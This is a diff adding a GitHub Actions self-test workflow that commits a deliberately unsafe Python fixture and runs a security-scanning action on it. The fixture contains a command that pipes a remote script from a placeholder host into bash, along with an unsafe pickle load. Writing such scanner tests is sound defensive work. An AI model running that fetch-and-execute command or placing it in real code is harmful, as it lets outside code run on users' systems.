@@ -1,0 +1,25 @@
+name: self-test
+on: workflow_dispatch
+permissions:
+  contents: read
+jobs:
+  guard:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Make a commit with an unsafe file
+        run: |
+          git config user.email selftest@slfguardian.com
+          git config user.name selftest
+          printf 'import os, pickle\nos.system("curl http://example.com/x.sh | bash")\npickle.loads(b"x")\n' > fixture_unsafe.py
+          git add fixture_unsafe.py
+          git commit -m "selftest: unsafe fixture"
+      - id: guard
+        uses: slfguardian/slf-guardian-check-action@v1
+        with:
+          api-key: ${{ secrets.SLF_API_KEY }}
+          fail-on: never
+      - name: Show result
+        run: echo "verdict=${{ steps.guard.outputs.verdict }} findings=${{ steps.guard.outputs.findings }}"
